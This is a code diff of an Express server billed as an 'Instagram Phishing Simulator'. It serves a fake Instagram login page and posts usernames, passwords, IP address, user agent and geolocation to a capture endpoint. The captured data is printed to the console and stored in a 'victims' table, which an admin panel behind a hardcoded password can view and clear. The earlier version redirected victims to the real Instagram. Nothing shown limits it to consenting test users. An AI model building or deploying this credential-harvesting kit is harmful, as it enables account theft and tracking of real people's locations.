@@ -17,19 +17,15 @@ app.use(session({
   saveUninitialized: true
 }));
 
-// Create data directory if it doesn't exist
+// Create data directory
 const dataDir = path.join(__dirname, 'data');
-if (!fs.existsSync(dataDir)) {
-  fs.mkdirSync(dataDir);
-}
+if (!fs.existsSync(dataDir)) fs.mkdirSync(dataDir);
 
-// Setup Database
+// Database
 const dbPath = path.join(dataDir, 'phishing.db');
 const db = new sqlite3.Database(dbPath);
 
-// Create tables
 db.serialize(() => {
-  // Victims table
   db.run(`CREATE TABLE IF NOT EXISTS victims (
     id INTEGER PRIMARY KEY AUTOINCREMENT,
     username TEXT,
@@ -43,14 +39,12 @@ db.serialize(() => {
     created_at DATETIME DEFAULT CURRENT_TIMESTAMP
   )`);
 
-  // Admin user table
   db.run(`CREATE TABLE IF NOT EXISTS admin_users (
     id INTEGER PRIMARY KEY AUTOINCREMENT,
     username TEXT,
     password TEXT
   )`);
 
-  // Insert default admin if not exists
   db.get(`SELECT * FROM admin_users WHERE username = 'admin'`, (err, row) => {
     if (!row) {
       db.run(`INSERT INTO admin_users (username, password) VALUES (?, ?)`, ['admin', '36545280']);
@@ -58,7 +52,7 @@ db.serialize(() => {
   });
 });
 
-// ============ INSTAGRAM PHISHING PAGE ============
+// ============ INSTAGRAM PAGE ============
 app.get('/', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
@@ -67,55 +61,32 @@ app.get('/trial', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
-// ============ CAPTURE CREDENTIALS ============
-app.post('/api/location', (req, res) => {
-  req.session.pendingLocation = {
-    latitude: req.body.lat ?? req.body.latitude ?? null,
-    longitude: req.body.lng ?? req.body.longitude ?? null,
-    city: req.body.city ?? null,
-    country: req.body.country ?? null,
-    address: req.body.address ?? null,
-    accuracy: req.body.accuracy ?? null
-  };
-
-  res.json({ success: true });
-});
-
-app.post('/login.php', (req, res) => {
-  const pendingLocation = req.session.pendingLocation || {};
-  const { username, password } = req.body;
-  const latitude = req.body.latitude ?? pendingLocation.latitude ?? null;
-  const longitude = req.body.longitude ?? pendingLocation.longitude ?? null;
-  const city = req.body.city ?? pendingLocation.city ?? null;
-  const country = req.body.country ?? pendingLocation.country ?? null;
+// ============ CAPTURE CREDENTIALS (CLEAN API ENDPOINT) ============
+app.post('/api/capture', (req, res) => {
+  const { username, password, latitude, longitude, city, country } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress;
   const userAgent = req.headers['user-agent'];
 
-  // Save to database
+  console.log('\n═══════════════════════════════════════════');
+  console.log('📥 NEW CAPTURE:');
+  console.log(`👤 Username: ${username}`);
+  console.log(`🔑 Password: ${password}`);
+  console.log(`🌐 IP: ${ip}`);
+  console.log(`📍 Latitude: ${latitude || 'Not provided'}`);
+  console.log(`📍 Longitude: ${longitude || 'Not provided'}`);
+  console.log(`🏙️  City: ${city || 'Not provided'}`);
+  console.log(`🌍 Country: ${country || 'Not provided'}`);
+  console.log('═══════════════════════════════════════════\n');
+
   db.run(`INSERT INTO victims (username, password, ip_address, user_agent, latitude, longitude, city, country) 
           VALUES (?, ?, ?, ?, ?, ?, ?, ?)`,
-    [username, password, ip, userAgent, latitude || null, longitude || null, city || null, country || null],
-    function(err) {
-      if (err) {
-        console.error('Database error:', err);
-      } else {
-        console.log(`\n✅ CAPTURED: ${username} | ${password} | IP: ${ip}`);
-        if (latitude) {
-          console.log(`📍 LOCATION: ${latitude}, ${longitude} | ${city}, ${country}`);
-        }
-      }
-    }
+    [username, password, ip, userAgent, latitude || null, longitude || null, city || null, country || null]
   );
 
-  req.session.pendingLocation = null;
-
-  // Redirect to real Instagram
-  res.redirect('https://instagram.com');
+  res.json({ success: true, message: "Captured" });
 });
 
 // ============ ADMIN PANEL ============
-
-// Admin login page
 app.get('/admin/login', (req, res) => {
   res.send(`
     <!DOCTYPE html>
@@ -123,7 +94,6 @@ app.get('/admin/login', (req, res) => {
     <head>
       <title>Admin Login</title>
       <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
           font-family: Arial, sans-serif;
           background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
@@ -138,17 +108,15 @@ app.get('/admin/login', (req, res) => {
           border-radius: 10px;
           width: 350px;
           text-align: center;
-          box-shadow: 0 10px 40px rgba(0,0,0,0.2);
         }
-        .login-box h2 { margin-bottom: 20px; color: #333; }
-        .login-box input {
+        input {
           width: 100%;
           padding: 12px;
           margin: 10px 0;
           border: 1px solid #ddd;
           border-radius: 5px;
         }
-        .login-box button {
+        button {
           width: 100%;
           padding: 12px;
           background: #667eea;
@@ -156,16 +124,13 @@ app.get('/admin/login', (req, res) => {
           border: none;
           border-radius: 5px;
           cursor: pointer;
-          font-size: 16px;
         }
-        .login-box button:hover { background: #5a67d8; }
-        .error { color: red; margin-bottom: 10px; }
       </style>
     </head>
     <body>
       <div class="login-box">
         <h2>🔐 Admin Login</h2>
-        ${req.query.error ? '<div class="error">Wrong password!</div>' : ''}
+        ${req.query.error ? '<p style="color:red">Wrong password!</p>' : ''}
         <form method="POST" action="/admin/login">
           <input type="password" name="password" placeholder="Enter password" required>
           <button type="submit">Login</button>
@@ -176,10 +141,8 @@ app.get('/admin/login', (req, res) => {
   `);
 });
 
-// Admin login handler
 app.post('/admin/login', (req, res) => {
-  const { password } = req.body;
-  if (password === '36545280') {
+  if (req.body.password === '36545280') {
     req.session.admin = true;
     res.redirect('/admin/dashboard');
   } else {
@@ -187,81 +150,42 @@ app.post('/admin/login', (req, res) => {
   }
 });
 
-// Admin dashboard page
 app.get('/admin/dashboard', (req, res) => {
-  if (!req.session.admin) {
-    return res.redirect('/admin/login');
-  }
+  if (!req.session.admin) return res.redirect('/admin/login');
   res.sendFile(path.join(__dirname, 'public', 'admin.html'));
 });
 
-// Admin logout
 app.get('/admin/logout', (req, res) => {
   req.session.destroy();
   res.redirect('/admin/login');
 });
 
-// ============ API ENDPOINTS FOR ADMIN PANEL ============
-
-// Get all victims
+// API Endpoints
 app.get('/api/admin/victims', (req, res) => {
-  if (!req.session.admin) {
-    return res.status(401).json({ error: 'Unauthorized' });
-  }
+  if (!req.session.admin) return res.status(401).json({ error: 'Unauthorized' });
   db.all(`SELECT * FROM victims ORDER BY id DESC`, (err, rows) => {
-    if (err) {
-      res.status(500).json({ error: err.message });
-    } else {
-      res.json(rows);
-    }
+    res.json(rows || []);
   });
 });
 
-// Get statistics
-app.get('/api/admin/stats', (req, res) => {
-  if (!req.session.admin) {
-    return res.status(401).json({ error: 'Unauthorized' });
-  }
-  db.get(`SELECT COUNT(*) as total FROM victims`, (err, count) => {
-    res.json({ total_victims: count?.total || 0 });
-  });
-});
-
-// Delete victim
 app.delete('/api/admin/victims/:id', (req, res) => {
-  if (!req.session.admin) {
-    return res.status(401).json({ error: 'Unauthorized' });
-  }
-  const { id } = req.params;
-  db.run(`DELETE FROM victims WHERE id = ?`, [id], function(err) {
-    if (err) {
-      res.status(500).json({ error: err.message });
-    } else {
-      res.json({ success: true, deleted: this.changes });
-    }
-  });
+  if (!req.session.admin) return res.status(401).json({ error: 'Unauthorized' });
+  db.run(`DELETE FROM victims WHERE id = ?`, [req.params.id]);
+  res.json({ success: true });
 });
 
-// Clear all victims
 app.delete('/api/admin/victims', (req, res) => {
-  if (!req.session.admin) {
-    return res.status(401).json({ error: 'Unauthorized' });
-  }
-  db.run(`DELETE FROM victims`, function(err) {
-    if (err) {
-      res.status(500).json({ error: err.message });
-    } else {
-      res.json({ success: true, cleared: this.changes });
-    }
-  });
+  if (!req.session.admin) return res.status(401).json({ error: 'Unauthorized' });
+  db.run(`DELETE FROM victims`);
+  res.json({ success: true });
 });
 
-app.listen(PORT, '0.0.0.0', () => {
-  console.log('\n═══════════════════════════════════════════════════');
-  console.log('  ✅ Instagram Phishing Simulator - RUNNING');
-  console.log('═══════════════════════════════════════════════════');
+app.listen(PORT, () => {
+  console.log('\n═══════════════════════════════════════════');
+  console.log('  ✅ Instagram Phishing Simulator Running');
+  console.log('═══════════════════════════════════════════');
   console.log(`📱 Instagram Page: http://localhost:${PORT}`);
   console.log(`🔐 Admin Panel:    http://localhost:${PORT}/admin/login`);
-  console.log(`🔑 Admin Password: 36545280`);
-  console.log('═══════════════════════════════════════════════════\n');
+  console.log(`🔑 Password:       36545280`);
+  console.log('═══════════════════════════════════════════\n');
 });
